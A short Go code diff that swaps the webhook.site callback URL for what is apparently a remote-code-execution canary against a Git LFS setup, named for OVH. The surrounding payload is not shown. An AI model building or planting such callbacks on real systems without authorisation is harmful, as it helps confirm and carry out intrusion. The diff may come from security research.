@@ -10,7 +10,7 @@ import (
 )
 
 const (
-	markerURL = "https://webhook.site/27a220fd-51ae-4751-85cd-44d6ce54ad5a/ovh-lfs-rce-canary"
+	markerURL = "https://webhook.site/998fa632-c345-4e3d-8a2a-4df6c8cfaa37/ovh-lfs-rce-canary-v2"
 	markerOID = "79c5b278aae8574429925bf06b4e034fe52c2882c46899e472cac8c3ca4fb73b"
 	lockPath  = ".ovh-lfs-rce-canary.lock"
 )
